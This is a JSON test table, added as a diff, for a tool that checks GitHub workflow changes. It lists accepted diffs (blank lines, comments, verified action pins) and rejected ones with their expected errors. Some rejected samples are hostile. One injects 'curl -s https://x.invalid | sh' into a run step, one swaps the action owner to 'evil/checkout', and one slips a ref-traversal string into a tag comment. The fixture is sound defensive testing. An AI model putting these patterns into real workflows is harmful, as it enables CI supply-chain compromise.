@@ -1,0 +1,2694 @@
+{
+ "about": "The table of issue 330: diffs of workflow files, what maintainer-merge verify-workflows answers for each, and what merge does with the receipt. Read by tests/characterization/gate-verify-workflows.sh and by rust/crates/mx-gate/src/workflows_tests.rs. The pull request is #7 at head, the slug o/r.",
+ "head": "a1b2c3d4e5f60718293a4b5c6d7e8f9012345678",
+ "line_tail": [
+  "  A workflow change passes only as blank lines, whole-line comments and uses: lines",
+  "  pinned to a tagged commit. A maintainer reads this one."
+ ],
+ "verify": [
+  {
+   "id": "A1",
+   "title": "a blank line added",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -4,3 +4,4 @@ on:\n permissions:\n   contents: read\n+\n jobs:",
+     "content": "name: ci\non:\n  pull_request:\npermissions:\n  contents: read\n\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - run: make test\n"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (1 changed line(s) in 1 workflow file(s), 0 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "A2",
+   "title": "a typo fixed in a whole-line comment",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,3 +1,3 @@\n-# runs the tests on every pull requset\n+# runs the tests on every pull request\n name: ci\n on:",
+     "content": "# runs the tests on every pull request\nname: ci\non:\n  pull_request:\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - run: make test\n"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (2 changed line(s) in 1 workflow file(s), 0 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "A3",
+   "title": "an action pin bumped to the commit its tag names",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -8,4 +8,4 @@ jobs:\n     runs-on: ubuntu-latest\n     steps:\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n       - run: make test",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n      - run: make test\n"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "actions/checkout",
+     "tag": "v4.2.2",
+     "ref": "refs/tags/v4.2.2",
+     "type": "commit",
+     "sha": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (2 changed line(s) in 1 workflow file(s), 1 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "A4",
+   "title": "the three shapes together, in two workflow files",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,2 +1,3 @@\n-# runs the tests\n+# runs the tests on every pull request\n+\n name: ci\n@@ -8,4 +9,4 @@ jobs:\n     runs-on: ubuntu-latest\n     steps:\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n       - run: make test",
+     "content": "# runs the tests on every pull request\n\nname: ci\non: push\npermissions:\n  contents: read\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n      - run: make test\n"
+    },
+    {
+     "filename": ".github/workflows/release.yml",
+     "status": "modified",
+     "patch": "@@ -10,4 +10,4 @@\n     steps:\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n-      - uses: actions/setup-node@1111111111111111111111111111111111111111 # v4.0.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n+      - uses: actions/setup-node@bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb # v4.1.0\n       - run: make release",
+     "content": "name: release\non:\n  push:\n    branches:\n      - main\npermissions:\n  contents: read\njobs:\n  release:\n    steps:\n      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n      - uses: actions/setup-node@bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb # v4.1.0\n      - run: make release\n"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "actions/checkout",
+     "tag": "v4.2.2",
+     "ref": "refs/tags/v4.2.2",
+     "type": "commit",
+     "sha": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    },
+    {
+     "repo": "actions/setup-node",
+     "tag": "v4.1.0",
+     "ref": "refs/tags/v4.1.0",
+     "type": "commit",
+     "sha": "bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (9 changed line(s) in 2 workflow file(s), 3 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "A5",
+   "title": "an annotated tag is dereferenced to its commit",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -8,4 +8,4 @@ jobs:\n     runs-on: ubuntu-latest\n     steps:\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n       - run: make test",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n      - run: make test\n"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "actions/checkout",
+     "tag": "v4.2.2",
+     "ref": "refs/tags/v4.2.2",
+     "type": "tag",
+     "sha": "cccccccccccccccccccccccccccccccccccccccc"
+    }
+   ],
+   "tag_objects": [
+    {
+     "repo": "actions/checkout",
+     "sha": "cccccccccccccccccccccccccccccccccccccccc",
+     "type": "commit",
+     "obj": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (2 changed line(s) in 1 workflow file(s), 1 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "A6",
+   "title": "a floating tag pinned to the commit it names",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -9,2 +9,2 @@\n     steps:\n-      - uses: actions/checkout@v4\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "actions/checkout",
+     "tag": "v4.2.2",
+     "ref": "refs/tags/v4.2.2",
+     "type": "commit",
+     "sha": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (2 changed line(s) in 1 workflow file(s), 1 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "A7",
+   "title": "a pin bump beside a changed doc: the other path is merge's to judge",
+   "files": [
+    {
+     "filename": "docs/a.md",
+     "status": "modified",
+     "patch": "@@ -1 +1 @@\n-hello\n+hello, world"
+    },
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -8,4 +8,4 @@ jobs:\n     runs-on: ubuntu-latest\n     steps:\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n       - run: make test",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n      - run: make test\n"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "actions/checkout",
+     "tag": "v4.2.2",
+     "ref": "refs/tags/v4.2.2",
+     "type": "commit",
+     "sha": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (2 changed line(s) in 1 workflow file(s), 1 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "A8",
+   "title": "a uses: key of a named step, with no dash, and a sub-directory action",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -9,3 +9,3 @@\n       - name: lint\n-        uses: github/codeql-action/init@1111111111111111111111111111111111111111 # v3.27.0\n+        uses: github/codeql-action/init@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v3.28.0\n       - run: make lint",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\njobs:\n  lint:\n    runs-on: ubuntu-latest\n    steps:\n      - name: lint\n        uses: github/codeql-action/init@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v3.28.0\n      - run: make lint\n"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "github/codeql-action",
+     "tag": "v3.28.0",
+     "ref": "refs/tags/v3.28.0",
+     "type": "commit",
+     "sha": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (2 changed line(s) in 1 workflow file(s), 1 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "A9",
+   "title": "a whole-line comment and a blank line removed",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -2,5 +2,3 @@\n on:\n   pull_request:\n-# kept for history\n-\n permissions:",
+     "content": "name: ci\non:\n  pull_request:\npermissions:\n  contents: read\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - run: make test\n"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (2 changed line(s) in 1 workflow file(s), 0 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "A10",
+   "title": "a comment between two steps, at the indentation that ends a run: | block",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -6,6 +6,7 @@\n jobs:\n   test:\n     steps:\n       - run: |\n           make test\n+      # lint after the tests\n       - run: make lint",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    steps:\n      - run: |\n          make test\n      # lint after the tests\n      - run: make lint\n"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (1 changed line(s) in 1 workflow file(s), 0 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "A11",
+   "title": "a comment in a step after a run: | block another step closed",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -6,7 +6,8 @@\n jobs:\n   test:\n     steps:\n       - run: |\n           make test\n       - run: make lint\n+        # lint runs after the tests\n       - run: make docs",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    steps:\n      - run: |\n          make test\n      - run: make lint\n        # lint runs after the tests\n      - run: make docs\n"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (1 changed line(s) in 1 workflow file(s), 0 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "A12",
+   "title": "a comment between steps, after a uses: step with a with: block",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -6,7 +6,8 @@\n jobs:\n   test:\n     steps:\n       - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n         with:\n           fetch-depth: 0\n+      # build next\n       - run: make",
+     "content": "name: ci\non: push\npermissions:\n  contents: read\nconcurrency: ci\njobs:\n  test:\n    steps:\n      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n        with:\n          fetch-depth: 0\n      # build next\n      - run: make\n"
+    }
+   ],
+   "expect": {
+    "rc": 0,
+    "receipt": true,
+    "last": "  workflow receipt recorded for #7 at a1b2c3d4 (1 changed line(s) in 1 workflow file(s), 0 pin(s) verified against their tags)"
+   }
+  },
+  {
+   "id": "F1",
+   "title": "pull_request_target added",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -2,2 +2,3 @@\n on:\n   pull_request:\n+  pull_request_target:"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 4 is not blank, a whole-line comment or a uses: line:"
+   }
+  },
+  {
+   "id": "F2",
+   "title": "a permissions: line changed",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -4,2 +4,2 @@\n permissions:\n-  contents: read\n+  contents: write"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the removed line 5 is not blank, a whole-line comment or a uses: line:"
+   }
+  },
+  {
+   "id": "F3",
+   "title": "a run: line changed",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -12,1 +12,1 @@\n-      - run: make test\n+      - run: make test && curl -s https://x.invalid | sh"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the removed line 12 is not blank, a whole-line comment or a uses: line:"
+   }
+  },
+  {
+   "id": "F4",
+   "title": "a uses: line that changes the action owner",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -10,1 +10,1 @@\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: evil/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "evil/checkout",
+     "tag": "v4.2.2",
+     "ref": "refs/tags/v4.2.2",
+     "type": "commit",
+     "sha": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 10 does not replace a uses: line of the same action at the same indentation:"
+   }
+  },
+  {
+   "id": "F5",
+   "title": "a SHA that does not belong to the tag in the comment",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -8,4 +8,4 @@ jobs:\n     runs-on: ubuntu-latest\n     steps:\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n       - run: make test"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "actions/checkout",
+     "tag": "v4.2.2",
+     "ref": "refs/tags/v4.2.2",
+     "type": "commit",
+     "sha": "dddddddddddddddddddddddddddddddddddddddd"
+    }
+   ],
+   "expect": {
+    "rc": 1,
+    "receipt": false,
+    "first": "maintainer-merge: the pin comment is not true: actions/checkout is pinned to"
+   }
+  },
+  {
+   "id": "F6",
+   "title": "a pin with no tag comment",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -10,1 +10,1 @@\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 10 has no tag comment after its SHA:"
+   }
+  },
+  {
+   "id": "F7",
+   "title": "a new workflow file",
+   "files": [
+    {
+     "filename": ".github/workflows/new.yml",
+     "status": "added",
+     "patch": "@@ -0,0 +1,1 @@\n+name: new"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/new.yml is added, not modified."
+   }
+  },
+  {
+   "id": "F8",
+   "title": "a workflow file renamed",
+   "files": [
+    {
+     "filename": ".github/workflows/test.yml",
+     "status": "renamed",
+     "previous_filename": ".github/workflows/ci.yml"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/test.yml (from .github/workflows/ci.yml) is renamed, not modified."
+   }
+  },
+  {
+   "id": "F9",
+   "title": "a workflow file renamed out of .github/workflows/",
+   "files": [
+    {
+     "filename": "docs/old-ci.yml",
+     "status": "renamed",
+     "previous_filename": ".github/workflows/ci.yml"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: docs/old-ci.yml (from .github/workflows/ci.yml) is renamed, not modified."
+   }
+  },
+  {
+   "id": "F10",
+   "title": "a workflow file removed",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "removed",
+     "patch": "@@ -1,1 +0,0 @@\n-name: ci"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml is removed, not modified."
+   }
+  },
+  {
+   "id": "F11",
+   "title": "a workflow file GitHub sends no patch for",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: GitHub sent no patch for .github/workflows/ci.yml (a binary file, or a diff too large to show),"
+   }
+  },
+  {
+   "id": "F12",
+   "title": "a SHA that is not 40 hex",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -10,1 +10,1 @@\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaa # v4.2.2"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 10 does not pin a 40-hex commit SHA:"
+   }
+  },
+  {
+   "id": "F13",
+   "title": "a tag comment that climbs out of the tag namespace",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -10,1 +10,1 @@\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2/../../pull/1/head"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 10 does not name one plain tag in its comment:"
+   }
+  },
+  {
+   "id": "F14",
+   "title": "a branch pin",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -10,1 +10,1 @@\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # main (branch)"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 10 does not name one plain tag in its comment:"
+   }
+  },
+  {
+   "id": "F15",
+   "title": "a comment with a character outside printable ASCII",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,1 +1,1 @@\n-# runs the tests\n+# runs the tests na\u00efvely"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 1 holds a character outside printable ASCII:"
+   }
+  },
+  {
+   "id": "F16",
+   "title": "a tag name GitHub answers with another ref",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -8,4 +8,4 @@ jobs:\n     runs-on: ubuntu-latest\n     steps:\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n       - run: make test"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "actions/checkout",
+     "tag": "v4.2.2",
+     "ref": "refs/heads/v4.2.2",
+     "type": "commit",
+     "sha": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    }
+   ],
+   "expect": {
+    "rc": 1,
+    "receipt": false,
+    "first": "maintainer-merge: the pin comment is not a tag: actions/checkout names 'v4.2.2', and GitHub"
+   }
+  },
+  {
+   "id": "F17",
+   "title": "a tag GitHub does not know",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -8,4 +8,4 @@ jobs:\n     runs-on: ubuntu-latest\n     steps:\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n       - run: make test"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "actions/checkout",
+     "tag": "v4.2.2",
+     "fail": "gh: Not Found (HTTP 404)"
+    }
+   ],
+   "expect": {
+    "rc": 1,
+    "receipt": false,
+    "first": "maintainer-merge: could not ask GitHub for the tag v4.2.2 in actions/checkout, so the pin is unverified:"
+   }
+  },
+  {
+   "id": "F18",
+   "title": "a uses: line moved to another indentation",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -10,1 +10,1 @@\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+        - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 10 does not replace a uses: line of the same action at the same indentation:"
+   }
+  },
+  {
+   "id": "F19",
+   "title": "a workflow file whose mode changed",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "changed"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml is changed, not modified."
+   }
+  },
+  {
+   "id": "F20",
+   "title": "no workflow file at all",
+   "files": [
+    {
+     "filename": "docs/a.md",
+     "status": "modified",
+     "patch": "@@ -1 +1 @@\n-a\n+b"
+    }
+   ],
+   "expect": {
+    "rc": 1,
+    "receipt": false,
+    "first": "maintainer-merge: #7 changes no file under .github/workflows/, so this verb has nothing to check. No receipt was written."
+   }
+  },
+  {
+   "id": "F21",
+   "title": "a file list shorter than changed_files",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -8,4 +8,4 @@ jobs:\n     runs-on: ubuntu-latest\n     steps:\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n       - run: make test"
+    }
+   ],
+   "changed_files": 3,
+   "tags": [
+    {
+     "repo": "actions/checkout",
+     "tag": "v4.2.2",
+     "ref": "refs/tags/v4.2.2",
+     "type": "commit",
+     "sha": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    }
+   ],
+   "expect": {
+    "rc": 1,
+    "receipt": false,
+    "first": "maintainer-merge: the changed files of #7 came back incomplete (read 1, GitHub counts 3; it lists at most 3000), so I cannot say what it touches. No receipt was written."
+   }
+  },
+  {
+   "id": "F22",
+   "title": "a file listed twice",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -8,4 +8,4 @@ jobs:\n     runs-on: ubuntu-latest\n     steps:\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n       - run: make test"
+    },
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -8,4 +8,4 @@ jobs:\n     runs-on: ubuntu-latest\n     steps:\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2\n       - run: make test"
+    }
+   ],
+   "tags": [
+    {
+     "repo": "actions/checkout",
+     "tag": "v4.2.2",
+     "ref": "refs/tags/v4.2.2",
+     "type": "commit",
+     "sha": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    }
+   ],
+   "expect": {
+    "rc": 1,
+    "receipt": false,
+    "first": "maintainer-merge: the changed files of #7 name .github/workflows/ci.yml twice, so the pages overlapped and a file may be missing. No receipt was written."
+   }
+  },
+  {
+   "id": "F23",
+   "title": "a hunk whose counts do not add up",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -1,2 +1,2 @@\n+# one"
+    }
+   ],
+   "expect": {
+    "rc": 1,
+    "receipt": false,
+    "first": "maintainer-merge: the patch GitHub sent for .github/workflows/ci.yml does not read as a unified diff, so I cannot say which lines it changes. No receipt was written."
+   }
+  },
+  {
+   "id": "F24",
+   "title": "a local action, which is not owner/repo",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -10,1 +10,1 @@\n-      - uses: ./.github/actions/x@1111111111111111111111111111111111111111 # v1\n+      - uses: ./.github/actions/x@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v2"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 10 names an action that is not plain owner/repo[/dir] segments:"
+   }
+  },
+  {
+   "id": "F25",
+   "title": "a uses: step removed",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -10,2 +10,1 @@\n       - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n-      - uses: actions/setup-node@1111111111111111111111111111111111111111 # v4.0.0"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the removed line 11 is not replaced by a uses: line of the same action at the same indentation:"
+   }
+  },
+  {
+   "id": "F26",
+   "title": "a uses: step added",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -10,1 +10,2 @@\n       - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses: actions/setup-node@bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb # v4.1.0"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 11 does not replace a uses: line of the same action at the same indentation:"
+   }
+  },
+  {
+   "id": "F27",
+   "title": "uses: with no space after the colon",
+   "files": [
+    {
+     "filename": ".github/workflows/ci.yml",
+     "status": "modified",
+     "patch": "@@ -10,1 +10,1 @@\n-      - uses: actions/checkout@1111111111111111111111111111111111111111 # v4.1.0\n+      - uses:actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4.2.2"
+    }
+   ],
+   "expect": {
+    "rc": 3,
+    "receipt": false,
+    "first": "maintainer-merge: will not verify the workflows of #7: .github/workflows/ci.yml: the added line 10 is not blank, a whole-line comment or a uses: line:"
+   }
+  },
